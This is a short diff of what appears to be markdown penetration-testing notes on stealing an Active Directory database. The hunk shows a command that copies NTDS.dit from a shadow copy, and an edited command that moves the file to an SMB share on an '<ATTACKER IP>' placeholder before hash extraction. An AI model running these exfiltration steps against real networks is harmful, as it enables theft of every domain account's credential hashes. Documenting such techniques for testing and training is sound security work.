@@ -77,7 +77,7 @@ cmd.exe /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\NTDS\NTD
 
 #### Transferring `NTDS.dit` to attack host
 ```bash
-cmd.exe /c move C:\NTDS\NTDS.dit \\<ATTACKER IP>\<SMB SHARE NAME>
+cmd.exe /c move <WHERE NTDS LIVES> \\<ATTACKER IP>\<SMB SHARE NAME>
 ```
 
 #### Extracting hashes from `NTDS.dit`
